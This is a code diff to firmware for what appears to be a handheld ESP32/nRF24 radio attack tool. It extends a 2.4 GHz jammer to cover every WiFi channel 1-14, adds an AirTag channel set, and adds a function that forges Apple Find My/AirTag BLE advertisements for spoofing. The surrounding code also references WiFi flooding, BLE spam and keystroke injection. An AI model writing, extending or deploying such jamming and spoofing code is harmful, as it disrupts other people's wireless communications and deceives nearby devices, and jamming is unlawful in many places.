@@ -65,7 +65,7 @@ const char *RF_BAND[]     = {"Full band", "WiFi ch 1", "WiFi ch 6", "WiFi ch 11"
                              "BLE adv (DIV)", "WiFi park 1/6/11", "WiFi flood ch1",
                              "WiFi flood ch6", "WiFi flood ch11", "WiFi flood hop",
                              "BLE park", "BLE 40 (all)", "BLE data 37",
-                             "BT 79 (classic)", "BT+BLE 80"};
+                             "BT 79 (classic)", "BT+BLE 80", "WiFi all 1-14"};
 const char *INJECT_KIND[] = {"Keystrokes", "Ducky script", "Mouse move"};
 const char *YESNO[]       = {"No", "Yes"};
 
@@ -104,7 +104,7 @@ const Param P_BTALL[]    = {{"Interval", 20, 500, 10, 40, "ms", nullptr, 0}};
 // iOS reacts to; Galaxy/Fast Pair/Swift Pair cover Android and Windows).
 enum SpoofKind : uint8_t {
   SPOOF_NEARBY, SPOOF_APPLE, SPOOF_APPLETV, SPOOF_SAMSUNG, SPOOF_SWIFT,
-  SPOOF_FASTPAIR, SPOOF_NAME
+  SPOOF_FASTPAIR, SPOOF_NAME, SPOOF_AIRTAG
 };
 struct SpoofProfile { const char *name; SpoofKind kind; uint32_t model; };
 static const SpoofProfile SPOOF_PROFILES[] = {
@@ -124,6 +124,8 @@ static const SpoofProfile SPOOF_PROFILES[] = {
     {"Pixel Buds A",      SPOOF_FASTPAIR, 0x8B66AB},
     {"Galaxy S23 Ultra",  SPOOF_FASTPAIR, 0x0577B1},
     {"Sony XM5",          SPOOF_FASTPAIR, 0x0E30C3},
+    {"AirTag",            SPOOF_AIRTAG,   0x0055},
+    {"AirTag Alt",        SPOOF_AIRTAG,   0x0030},
 };
 constexpr int SPOOF_N = sizeof(SPOOF_PROFILES) / sizeof(SPOOF_PROFILES[0]);
 
@@ -137,18 +139,21 @@ static const uint8_t PROTO_BT_CLASSIC[] = {32, 34, 46, 48, 50, 52, 0, 1, 2, 4, 6
                                             22, 24, 26, 28, 30, 74, 76, 78, 80};
 static const uint8_t PROTO_WIFI[] = {2, 7, 12, 17, 22, 27, 32, 37, 42, 47, 52, 57, 62, 67, 72};
 static const uint8_t PROTO_ZIGBEE[] = {5, 10, 15, 20, 25, 30, 35, 40, 45, 50, 55, 60, 65, 70, 75, 80};
+static const uint8_t PROTO_AIRTAG[] = {2, 26, 80};  // 2402 / 2426 / 2480 MHz (BLE 37/38/39)
+static uint8_t PROTO_WIFI_ALL[85];  // 2400..2484 MHz, every WiFi 1-14 channel
 static uint8_t PROTO_BT5[62];     // 2402..2524 in 2 MHz steps (BT5 long range)
 static uint8_t PROTO_FULL[126];   // whole nRF24 range
 static uint8_t PROTO_CUSTOM[1] = {2};
 const char *PROTO_NAME[] = {"BLE adv", "BLE data", "BT classic", "WiFi 2.4G",
-                            "BT 5", "Zigbee", "Full band", "Custom"};
-const Param P_PROTO[]    = {{"Protocol", 0, 7, 1, 0, "", CH(PROTO_NAME)},
+                            "BT 5", "Zigbee", "Full band", "Custom",
+                            "WiFi all", "AirTag"};
+const Param P_PROTO[]    = {{"Protocol", 0, 9, 1, 0, "", CH(PROTO_NAME)},
                              {"Channel", 0, 125, 1, 2, "", nullptr, 0}};
 const Param P_MJINJ[]    = {{"Payload", 0, 2, 1, 0, "", CH(INJECT_KIND)}};
 const Param P_PFLOOD[]   = {{"Channel", 0, 125, 1, 2, "", nullptr, 0},
                             {"Rate", 1, 100, 5, 50, "k/s", nullptr, 0}};
 const char *JAM_SWEEP[]   = {"Chirp", "Clean", "Random"};
-const Param P_JAM[]      = {{"Band", 0, 14, 1, 0, "", CH(RF_BAND)},
+const Param P_JAM[]      = {{"Band", 0, 15, 1, 0, "", CH(RF_BAND)},
                             {"Dwell", 1, 50, 1, 5, "ms", nullptr, 0},
                             {"Sweep", 0, 2, 1, 0, "", CH(JAM_SWEEP)}};
 
@@ -416,7 +421,8 @@ void nrfPickRow(int i, kit::Row &r) {
 
 void spoofRow(int i, kit::Row &r) {
   static const char *KIND[] = {"Apple popup", "Apple TV / HomePod", "Galaxy / Samsung",
-                                "Windows Swift Pair", "Android Fast Pair", "Name advert"};
+                                "Windows Swift Pair", "Android Fast Pair", "Name advert",
+                                "AirTag (Find My)"};
   const SpoofProfile &p = SPOOF_PROFILES[i];
   const int k = (int)p.kind - 1;
   r.label = p.name;
@@ -550,6 +556,7 @@ void jammerHop(int band) {
   if (band == 1) { lo = 1; hi = 23; }     // 2401-2423 MHz
   else if (band == 2) { lo = 26; hi = 48; } // 2426-2448 MHz
   else if (band == 3) { lo = 51; hi = 73; } // 2451-2473 MHz
+  else if (band == 15) { lo = 0; hi = 84; }  // 2400-2484, WiFi 1-14
   const int span = hi - lo + 1;
   for (int s = 0; s < jamSlots; ++s) {
     const int radio = rx24::carrierRadio(s);
@@ -630,6 +637,7 @@ void jamTask(void *) {
       if (band == 1) { lo = 1; hi = 23; }
       else if (band == 2) { lo = 26; hi = 48; }
       else if (band == 3) { lo = 51; hi = 73; }
+      else if (band == 15) { lo = 0; hi = 84; }
       const int span = hi - lo + 1;
       for (int s = 0; s < jamSlots; ++s) {
         const int r = rx24::carrierRadio(s);
@@ -651,6 +659,7 @@ void protoFill() {
   if (done) return;
   for (int i = 0; i < 62; ++i) PROTO_BT5[i] = (uint8_t)(2 + i * 2);
   for (int i = 0; i < 126; ++i) PROTO_FULL[i] = (uint8_t)i;
+  for (int i = 0; i < 85; ++i) PROTO_WIFI_ALL[i] = (uint8_t)i;
   done = true;
 }
 
@@ -974,6 +983,23 @@ uint8_t buildNamedAdv(uint8_t *out, const char *name) {
   out[4] = 0x09;                                  // complete local name
   memcpy(out + 5, nm, n);
   return (uint8_t)(5 + n);
+}
+
+// Apple Find My / proximity-pairing packet for an AirTag (ESP32-DIV layout):
+// 1e ff 4c 00 07 19 05 <model hi> <model lo> 55 rr rr rr 00 00 + 16 random.
+uint8_t buildAirTagPacket(uint8_t *out, uint16_t model) {
+  int i = 0;
+  out[i++] = 0x1e; out[i++] = 0xff; out[i++] = 0x4c; out[i++] = 0x00;
+  out[i++] = 0x07; out[i++] = 0x19; out[i++] = 0x05;
+  out[i++] = (uint8_t)(model >> 8);
+  out[i++] = (uint8_t)(model & 0xff);
+  out[i++] = 0x55;
+  out[i++] = (uint8_t)((esp_random() % 10) << 4 | (esp_random() % 10));
+  out[i++] = (uint8_t)esp_random();
+  out[i++] = (uint8_t)esp_random();
+  out[i++] = 0x00; out[i++] = 0x00;
+  for (; i < 31; ++i) out[i] = (uint8_t)esp_random();
+  return 31;
 }
 
 uint8_t buildSamsungBuds(uint8_t *out, uint8_t variant) {
@@ -1328,6 +1354,8 @@ void attackStart() {
         case 4: ch = PROTO_BT5; n = (int)sizeof PROTO_BT5; break;
         case 5: ch = PROTO_ZIGBEE; n = (int)sizeof PROTO_ZIGBEE; break;
         case 6: ch = PROTO_FULL; n = (int)sizeof PROTO_FULL; break;
+        case 8: ch = PROTO_WIFI_ALL; n = (int)sizeof PROTO_WIFI_ALL; break;
+        case 9: ch = PROTO_AIRTAG; n = (int)sizeof PROTO_AIRTAG; break;
         default:
           PROTO_CUSTOM[0] = (uint8_t)paramFind("hannel", 2);
           ch = PROTO_CUSTOM; n = 1; break;
@@ -1625,6 +1653,7 @@ void spoofSend(int i) {
     case SPOOF_SAMSUNG:  n = buildSamsungBuds(d, (uint8_t)p.model);        conn = false; break;
     case SPOOF_SWIFT:    n = buildSwiftPair(d, p.name);                    conn = true;  break;
     case SPOOF_FASTPAIR: n = buildFastPair(d, p.model);                    conn = true;  break;
+    case SPOOF_AIRTAG:   n = buildAirTagPacket(d, (uint16_t)p.model);      conn = false; break;
     default:             n = buildNamedAdv(d, p.name);                     conn = true;  break;
   }
   if (!n || !bleHostStart()) { pushLog("!BLE send failed"); return; }
